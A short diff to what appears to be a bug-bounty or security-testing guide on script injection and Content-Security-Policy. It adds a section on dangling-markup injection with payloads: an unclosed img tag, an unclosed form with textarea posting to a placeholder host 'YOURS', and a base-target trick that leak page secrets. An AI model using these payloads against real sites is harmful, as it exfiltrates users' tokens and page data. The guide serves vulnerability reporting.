@@ -50,3 +50,7 @@ Do not report
 
 Fix
 - First the injection. Then script-src 'nonce-RANDOM' 'strict-dynamic'; object-src 'none'; base-uri 'none', with a new nonce per answer.
+
+## Also: dangling markup
+- No script runs, but HTML lands before a secret: an open <img src='https://YOURS/? swallows the page up to the next quote (Chrome refuses such addresses with both a new line and <);
+  <form action=https://YOURS><button>go</button><textarea name=d> without an end takes the rest; <base target=' puts it in window.name. Your own token as proof.
